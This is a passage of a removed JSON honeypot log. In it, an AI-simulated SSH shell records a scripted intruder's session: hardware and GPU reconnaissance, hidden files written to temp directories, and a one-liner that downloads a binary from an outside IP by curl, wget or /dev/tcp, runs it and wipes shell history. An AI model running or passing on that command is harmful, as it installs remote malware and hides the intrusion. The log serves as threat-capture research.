-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecOpened",
-          "DurationSeconds": 16.3126599,
-          "TimeToCompromiseMs": 16312
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:08.6093748Z",
-        "Event": "command",
-        "Sequence": 20,
-        "ChannelId": "f00b3561-a12d-42c1-b2f6-beaa468e7f57",
-        "ExchangeId": "58e75491eb1244d5:000005",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 5,
-          "ShellMessageNumber": 1,
-          "Command": "nvidia-smi -q | grep \u0022Product Name\u0022 | head -n 1 | awk \u0027{print $4, $5, $6, $7, $8, $9}\u0027 || echo \u0027No\u0027 ",
-          "CommandSequenceLatencyMs": 5,
-          "ActorAutomationHint": "scripted",
-          "DeliveryChannel": "exec",
-          "SemanticComplexity": 44,
-          "MitreAttackTechniques": [
-            "Execution"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:08.6145631Z",
-        "Event": "command_result",
-        "Sequence": 21,
-        "ChannelId": "f00b3561-a12d-42c1-b2f6-beaa468e7f57",
-        "ExchangeId": "58e75491eb1244d5:000005",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 5,
-          "ShellMessageNumber": 1,
-          "Command": "nvidia-smi -q | grep \u0022Product Name\u0022 | head -n 1 | awk \u0027{print $4, $5, $6, $7, $8, $9}\u0027 || echo \u0027No\u0027 ",
-          "Response": "NVIDIA A100-SXM4-80GB",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "cache",
-          "FailedCommand": false,
-          "ResponseDurationMs": 0,
-          "TuringMultiplier": 0.2
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:08.6253196Z",
-        "Event": "shell_session_end",
-        "Sequence": 22,
-        "ChannelId": "f00b3561-a12d-42c1-b2f6-beaa468e7f57",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecCompleted",
-          "DurationSeconds": 16.3336267
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:09.7597144Z",
-        "Event": "shell_session_start",
-        "Sequence": 23,
-        "ChannelId": "dbaf9665-0374-4932-80ab-a012b89b333d",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecOpened",
-          "DurationSeconds": 17.4680195,
-          "TimeToCompromiseMs": 17468
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:09.764491Z",
-        "Event": "command",
-        "Sequence": 24,
-        "ChannelId": "dbaf9665-0374-4932-80ab-a012b89b333d",
-        "ExchangeId": "58e75491eb1244d5:000006",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 6,
-          "ShellMessageNumber": 1,
-          "Command": "nvidia-smi -q | grep \u0022Attached GPUs\u0022 | awk \u0027{print $4}\u0027 \u0026\u0026 echo \u0027\u0027 || echo \u0027No\u0027",
-          "CommandSequenceLatencyMs": 4,
-          "ActorAutomationHint": "scripted",
-          "DeliveryChannel": "exec",
-          "SemanticComplexity": 30,
-          "MitreAttackTechniques": [
-            "Execution"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:09.7649955Z",
-        "Event": "command_result",
-        "Sequence": 25,
-        "ChannelId": "dbaf9665-0374-4932-80ab-a012b89b333d",
-        "ExchangeId": "58e75491eb1244d5:000006",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 6,
-          "ShellMessageNumber": 1,
-          "Command": "nvidia-smi -q | grep \u0022Attached GPUs\u0022 | awk \u0027{print $4}\u0027 \u0026\u0026 echo \u0027\u0027 || echo \u0027No\u0027",
-          "Response": "2",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "cache",
-          "FailedCommand": false,
-          "ResponseDurationMs": 0,
-          "TuringMultiplier": 0.2
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:09.7776372Z",
-        "Event": "shell_session_end",
-        "Sequence": 26,
-        "ChannelId": "dbaf9665-0374-4932-80ab-a012b89b333d",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecCompleted",
-          "DurationSeconds": 17.4859447
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:12.558898Z",
-        "Event": "shell_session_start",
-        "Sequence": 27,
-        "ChannelId": "2565bc5d-e1f6-47de-9857-d7bf0bcb0132",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecOpened",
-          "DurationSeconds": 20.2672031,
-          "TimeToCompromiseMs": 20267
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:12.5647808Z",
-        "Event": "command",
-        "Sequence": 28,
-        "ChannelId": "2565bc5d-e1f6-47de-9857-d7bf0bcb0132",
-        "ExchangeId": "58e75491eb1244d5:000007",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 7,
-          "ShellMessageNumber": 1,
-          "Command": "for d in /dev/shm /var/tmp /tmp; do printf \u0027%s\u0027 \u0027VWJ1bnR1QDEyMw==\u0027 | base64 -d \u003E \u0022$d/.wall_06915271\u0022; done",
-          "CommandSequenceLatencyMs": 5,
-          "ActorAutomationHint": "scripted",
-          "DeliveryChannel": "exec",
-          "SemanticComplexity": 24,
-          "MitreAttackTechniques": [
-            "Execution"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:14.2002169Z",
-        "Event": "command_result",
-        "Sequence": 29,
-        "ChannelId": "2565bc5d-e1f6-47de-9857-d7bf0bcb0132",
-        "ExchangeId": "58e75491eb1244d5:000007",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 7,
-          "ShellMessageNumber": 1,
-          "Command": "for d in /dev/shm /var/tmp /tmp; do printf \u0027%s\u0027 \u0027VWJ1bnR1QDEyMw==\u0027 | base64 -d \u003E \u0022$d/.wall_06915271\u0022; done",
-          "Response": "",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "llm",
-          "FailedCommand": false,
-          "ResponseDurationMs": 1634,
-          "PromptTokens": 3648,
-          "CompletionTokens": 4,
-          "TuringMultiplier": 0.33
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:14.2089075Z",
-        "Event": "shell_session_end",
-        "Sequence": 30,
-        "ChannelId": "2565bc5d-e1f6-47de-9857-d7bf0bcb0132",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecCompleted",
-          "DurationSeconds": 21.9172149
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:15.0865017Z",
-        "Event": "shell_session_start",
-        "Sequence": 31,
-        "ChannelId": "eece9f02-dd8d-4263-8cfd-662706dfa13d",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecOpened",
-          "DurationSeconds": 22.7948068,
-          "TimeToCompromiseMs": 22794
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:15.0923099Z",
-        "Event": "command",
-        "Sequence": 32,
-        "ChannelId": "eece9f02-dd8d-4263-8cfd-662706dfa13d",
-        "ExchangeId": "58e75491eb1244d5:000008",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 8,
-          "ShellMessageNumber": 1,
-          "Command": "curl -sSL http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG -o ~/.sysmonitor 2\u003E/dev/null || wget -qO ~/.sysmonitor http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG 2\u003E/dev/null || { exec 3\u003C\u003E/dev/tcp/103.160.59.94/28816 \u0026\u0026 echo -e \u0022GET /CZRmrtxnrNONBXhwfFeqjNfBrliNaShG HTTP/1.1\\r\\nHost: 103.160.59.94\\r\\nConnection: close\\r\\n\\r\\n\u0022 \u003E\u00263 \u0026\u0026 cat \u003C\u00263 | sed \u00221,/^\\r$/d\u0022 \u003E ~/.sysmonitor; }; chmod \u002Bx ~/.sysmonitor \u0026\u0026 ~/.sysmonitor \u0026\u0026 history -c \u0026\u0026 history -w",
-          "CommandSequenceLatencyMs": 5,
-          "ActorAutomationHint": "scripted",
-          "DeliveryChannel": "exec",
-          "PayloadUrls": [
-            "http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG"
-          ],
-          "EgressTargets": [
-            "-sSL",
-            "-qO"
-          ],
-          "SemanticComplexity": 85,
-          "AssetValuePerceptionScore": 26,
-          "MitreAttackTechniques": [
-            "Execution",
-            "Command and Control"
-          ]
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:15.0958965Z",
-        "Event": "payload_capture",
-        "Sequence": 35,
-        "ChannelId": "eece9f02-dd8d-4263-8cfd-662706dfa13d",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Url": "http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG",
-          "Status": "too_large",
-          "HttpStatusCode": 200,
-          "BytesCaptured": 10476256,
-          "Sha256": "e605856294f79c18b955831208439e4ae75caa1e7b1d5e37d3d2b104c0d91d41"
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:15.1007007Z",
-        "Event": "command_result",
-        "Sequence": 33,
-        "ChannelId": "eece9f02-dd8d-4263-8cfd-662706dfa13d",
-        "ExchangeId": "58e75491eb1244d5:000008",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "MessageNumber": 8,
-          "ShellMessageNumber": 1,
-          "Command": "curl -sSL http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG -o ~/.sysmonitor 2\u003E/dev/null || wget -qO ~/.sysmonitor http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG 2\u003E/dev/null || { exec 3\u003C\u003E/dev/tcp/103.160.59.94/28816 \u0026\u0026 echo -e \u0022GET /CZRmrtxnrNONBXhwfFeqjNfBrliNaShG HTTP/1.1\\r\\nHost: 103.160.59.94\\r\\nConnection: close\\r\\n\\r\\n\u0022 \u003E\u00263 \u0026\u0026 cat \u003C\u00263 | sed \u00221,/^\\r$/d\u0022 \u003E ~/.sysmonitor; }; chmod \u002Bx ~/.sysmonitor \u0026\u0026 ~/.sysmonitor \u0026\u0026 history -c \u0026\u0026 history -w",
-          "Response": "",
-          "LlmModel": "openai/gpt-6.1-terra",
-          "ResponseSource": "cache",
-          "FailedCommand": false,
-          "ResponseDurationMs": 0,
-          "TuringMultiplier": 0.2
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:15.109699Z",
-        "Event": "shell_session_end",
-        "Sequence": 34,
-        "ChannelId": "eece9f02-dd8d-4263-8cfd-662706dfa13d",
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "Username": "ubuntu",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "ExecCompleted",
-          "DurationSeconds": 22.8180063
-        }
-      },
-      {
-        "Timestamp": "2026-11-12T06:46:48.9033386Z",
-        "Event": "session_end",
-        "Sequence": 36,
-        "Data": {
-          "RemoteEndpoint": "77.239.124.79:55106",
-          "ClientVersion": "SSH-2.0-Go",
-          "SshBanner": "SSH-2.0-OpenSSH_6.6.1",
-          "State": "Disconnected",
-          "DurationSeconds": 56.6116438
-        }
-      }
-    ],
-    "ShellOpened": true,
-    "TimeToCompromiseMs": 6986,
-    "CommandCount": 8,
-    "Commands": [
-      {
-        "Sequence": 4,
-        "ChannelId": "51a44a4e-4b3c-4665-934a-25446bb29fd3",
-        "ExchangeId": "58e75491eb1244d5:000001",
-        "MessageNumber": 1,
-        "ShellMessageNumber": 1,
-        "Command": "uname -s -v -n -r -m",
-        "Timestamp": "2026-11-12T06:45:59.2984724Z",
-        "CommandSequenceLatencyMs": 20,
-        "ActorAutomationHint": "scripted",
-        "DeliveryChannel": "exec",
-        "DiscoveryDepthScore": 1,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 6,
-        "AssetValuePerceptionScore": 8,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-12T06:45:59.3239965Z",
-        "Response": "Linux omegablack 5.15.144-omegablack #1 SMP x86_64",
-        "ResponseDurationMs": 4,
-        "PromptTokens": 0,
-        "CompletionTokens": 0,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "cache",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.2,
-        "MitreAttackTechniques": [
-          "Execution",
-          "Discovery"
-        ],
-        "MitreTechnique": "T1082 System Information Discovery",
-        "InferredObjective": "Determine Linux kernel version, OS release, and CPU architecture"
-      },
-      {
-        "Sequence": 8,
-        "ChannelId": "9b839c33-3627-4f26-868e-7fb219343c68",
-        "ExchangeId": "58e75491eb1244d5:000002",
-        "MessageNumber": 2,
-        "ShellMessageNumber": 1,
-        "Command": "nproc 2\u003E/dev/null || grep -c ^processor /proc/cpuinfo",
-        "Timestamp": "2026-11-12T06:46:04.2518462Z",
-        "CommandSequenceLatencyMs": 9,
-        "ActorAutomationHint": "scripted",
-        "DeliveryChannel": "exec",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 11,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-12T06:46:04.2596087Z",
-        "Response": "96",
-        "ResponseDurationMs": 0,
-        "PromptTokens": 0,
-        "CompletionTokens": 0,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "cache",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.2,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1082 System Information Discovery",
-        "InferredObjective": "Profile host hardware capabilities, CPU cores, RAM, and distribution baseline"
-      },
-      {
-        "Sequence": 12,
-        "ChannelId": "d61b3f81-1ce5-4c41-8b8c-37d28864300c",
-        "ExchangeId": "58e75491eb1244d5:000003",
-        "MessageNumber": 3,
-        "ShellMessageNumber": 1,
-        "Command": "uptime 2\u003E/dev/null | awk -F\u0027( up |,|load)\u0027 \u0027{gsub(/^[ \\t]\u002B|[ \\t]\u002B$/,\u0022\u0022,$2); print $2}\u0027 | head -n1",
-        "Timestamp": "2026-11-12T06:46:05.5930908Z",
-        "CommandSequenceLatencyMs": 5,
-        "ActorAutomationHint": "scripted",
-        "DeliveryChannel": "exec",
-        "DiscoveryDepthScore": 1,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 33,
-        "AssetValuePerceptionScore": 8,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-12T06:46:05.6025456Z",
-        "Response": "111 days",
-        "ResponseDurationMs": 1,
-        "PromptTokens": 0,
-        "CompletionTokens": 0,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "cache",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.2,
-        "MitreAttackTechniques": [
-          "Execution",
-          "Discovery"
-        ],
-        "MitreTechnique": "T1082 System Information Discovery",
-        "InferredObjective": "Measure system uptime and evaluate host stability and administrator activity"
-      },
-      {
-        "Sequence": 16,
-        "ChannelId": "7de853d8-f2f4-4f27-8ef4-bdc09601e5e5",
-        "ExchangeId": "58e75491eb1244d5:000004",
-        "MessageNumber": 4,
-        "ShellMessageNumber": 1,
-        "Command": "LC_ALL=C lscpu | awk -F: \u0027/Model name/ {gsub(/^[ \\t]\u002B/, \u0022\u0022, $2); print $2; exit}\u0027",
-        "Timestamp": "2026-11-12T06:46:07.2798342Z",
-        "CommandSequenceLatencyMs": 7,
-        "ActorAutomationHint": "scripted",
-        "DeliveryChannel": "exec",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 24,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-12T06:46:07.2900656Z",
-        "Response": "Intel(R) Xeon(R) Platinum 8259CL CPU @ 2.50GHz",
-        "ResponseDurationMs": 0,
-        "PromptTokens": 0,
-        "CompletionTokens": 0,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "cache",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.2,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1082 System Information Discovery",
-        "InferredObjective": "Profile host hardware capabilities, CPU cores, RAM, and distribution baseline"
-      },
-      {
-        "Sequence": 20,
-        "ChannelId": "f00b3561-a12d-42c1-b2f6-beaa468e7f57",
-        "ExchangeId": "58e75491eb1244d5:000005",
-        "MessageNumber": 5,
-        "ShellMessageNumber": 1,
-        "Command": "nvidia-smi -q | grep \u0022Product Name\u0022 | head -n 1 | awk \u0027{print $4, $5, $6, $7, $8, $9}\u0027 || echo \u0027No\u0027 ",
-        "Timestamp": "2026-11-12T06:46:08.6093748Z",
-        "CommandSequenceLatencyMs": 5,
-        "ActorAutomationHint": "scripted",
-        "DeliveryChannel": "exec",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 44,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-12T06:46:08.6145631Z",
-        "Response": "NVIDIA A100-SXM4-80GB",
-        "ResponseDurationMs": 0,
-        "PromptTokens": 0,
-        "CompletionTokens": 0,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "cache",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.2,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1082 System Information Discovery",
-        "InferredObjective": "Enumerate GPU compute accelerators and VRAM for workload or mining suitability"
-      },
-      {
-        "Sequence": 24,
-        "ChannelId": "dbaf9665-0374-4932-80ab-a012b89b333d",
-        "ExchangeId": "58e75491eb1244d5:000006",
-        "MessageNumber": 6,
-        "ShellMessageNumber": 1,
-        "Command": "nvidia-smi -q | grep \u0022Attached GPUs\u0022 | awk \u0027{print $4}\u0027 \u0026\u0026 echo \u0027\u0027 || echo \u0027No\u0027",
-        "Timestamp": "2026-11-12T06:46:09.764491Z",
-        "CommandSequenceLatencyMs": 4,
-        "ActorAutomationHint": "scripted",
-        "DeliveryChannel": "exec",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 30,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-12T06:46:09.7649955Z",
-        "Response": "2",
-        "ResponseDurationMs": 0,
-        "PromptTokens": 0,
-        "CompletionTokens": 0,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "cache",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.2,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1082 System Information Discovery",
-        "InferredObjective": "Enumerate GPU compute accelerators and VRAM for workload or mining suitability"
-      },
-      {
-        "Sequence": 28,
-        "ChannelId": "2565bc5d-e1f6-47de-9857-d7bf0bcb0132",
-        "ExchangeId": "58e75491eb1244d5:000007",
-        "MessageNumber": 7,
-        "ShellMessageNumber": 1,
-        "Command": "for d in /dev/shm /var/tmp /tmp; do printf \u0027%s\u0027 \u0027VWJ1bnR1QDEyMw==\u0027 | base64 -d \u003E \u0022$d/.wall_06915271\u0022; done",
-        "Timestamp": "2026-11-12T06:46:12.5647808Z",
-        "CommandSequenceLatencyMs": 5,
-        "ActorAutomationHint": "scripted",
-        "DeliveryChannel": "exec",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [],
-        "EgressTargets": [],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 24,
-        "AssetValuePerceptionScore": 0,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-12T06:46:14.2002169Z",
-        "Response": "",
-        "ResponseDurationMs": 1634,
-        "PromptTokens": 3648,
-        "CompletionTokens": 4,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.33,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1059.004 Unix Shell",
-        "InferredObjective": "Interactive shell command execution and environment probing"
-      },
-      {
-        "Sequence": 32,
-        "ChannelId": "eece9f02-dd8d-4263-8cfd-662706dfa13d",
-        "ExchangeId": "58e75491eb1244d5:000008",
-        "MessageNumber": 8,
-        "ShellMessageNumber": 1,
-        "Command": "curl -sSL http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG -o ~/.sysmonitor 2\u003E/dev/null || wget -qO ~/.sysmonitor http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG 2\u003E/dev/null || { exec 3\u003C\u003E/dev/tcp/103.160.59.94/28816 \u0026\u0026 echo -e \u0022GET /CZRmrtxnrNONBXhwfFeqjNfBrliNaShG HTTP/1.1\\r\\nHost: 103.160.59.94\\r\\nConnection: close\\r\\n\\r\\n\u0022 \u003E\u00263 \u0026\u0026 cat \u003C\u00263 | sed \u00221,/^\\r$/d\u0022 \u003E ~/.sysmonitor; }; chmod \u002Bx ~/.sysmonitor \u0026\u0026 ~/.sysmonitor \u0026\u0026 history -c \u0026\u0026 history -w",
-        "Timestamp": "2026-11-12T06:46:15.0923099Z",
-        "CommandSequenceLatencyMs": 5,
-        "ActorAutomationHint": "scripted",
-        "DeliveryChannel": "exec",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [
-          "http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG"
-        ],
-        "EgressTargets": [
-          "-sSL",
-          "-qO"
-        ],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 85,
-        "AssetValuePerceptionScore": 26,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-12T06:46:15.1007007Z",
         "Response": "",
         "ResponseDurationMs": 0,
         "PromptTokens": 0,
